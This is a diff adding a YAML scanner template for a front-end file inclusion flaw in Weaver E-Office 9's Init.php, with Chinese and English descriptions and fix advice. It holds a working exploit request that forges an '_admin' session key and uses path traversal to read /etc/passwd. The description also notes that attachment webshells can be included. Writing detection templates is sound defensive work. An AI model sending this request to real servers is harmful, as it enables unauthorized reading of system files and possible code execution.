@@ -1,0 +1,79 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0502
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /E-mobile/App/Init.php?weiApi=1&sessionkey=ee651bec023d0db0c233fcb562ec7673_admin&m=12344554_../../../../../etc/passwd
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 以 weiApi 模式携带 _admin 后缀 sessionkey 与路径穿越 m 参数读取 /etc/passwd
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: regex
+    ResponseIndex: -1
+    Target: body
+    Condition: match
+    Content: 'root:[x*]?:0:0:'
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: CWE-98
+CvssScore: "8.6"
+Fingerprint: ""
+Lang:
+  - java
+  - php
+Tech:
+  - weaver
+Tags:
+  - lfi
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 泛微 E-Office Init.php 前台文件包含
+    Description: |-
+      泛微 E-Office 的 /E-mobile/App/Init.php 入口在校验 sessionkey 后缀（_admin）后按 m 参数
+      动态包含文件：m=数字_../../ 路径可包含 Web 目录外任意文件（如附件里的 webshell、/etc/passwd）。
+      （**文件内容判定**）：携带 _admin 后缀 sessionkey 与 m=12344554_../../../../../etc/passwd，
+      响应命中 root:x:0:0: 即判定。已知边界：sessionkey 校验严格（需真实会话）的版本漏报；
+      仅适用于 E-Office9 存在 Init.php 动态包含的版本。
+    Solution: 升级泛微 E-Office 到官方修复版本；Init.php 对 m 参数做白名单（仅允许附件目录内文件）；清理 attachment 目录可疑文件。
+    AffectedProducts: 泛微 E-Office 9
+  en:
+    Name: Weaver E-Office Init.php Front-end File Inclusion
+    Description: |-
+      The /E-mobile/App/Init.php entry of Weaver E-Office includes files dynamically by the m
+      parameter after validating the sessionkey suffix (_admin): m=<number>_<../ path> can include any file
+      outside the web directory (webshells in attachments, /etc/passwd).
+      Judgment basis (**file content judgment**): with the _admin-suffixed sessionkey and
+      m=12344554_../../../../../etc/passwd, a response containing root:x:0:0: confirms it.
+      Known limitations: versions with strict sessionkey validation (real sessions required) miss; only applies
+      to E-Office9 builds with the Init.php dynamic inclusion.
+    Solution: Upgrade Weaver E-Office to the official fixed version; whitelist the m parameter (attachment directory only); clean suspicious files under attachment.
+    AffectedProducts: Weaver E-Office 9
+PocType: yaml
+AddTime: 2026-09-28T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
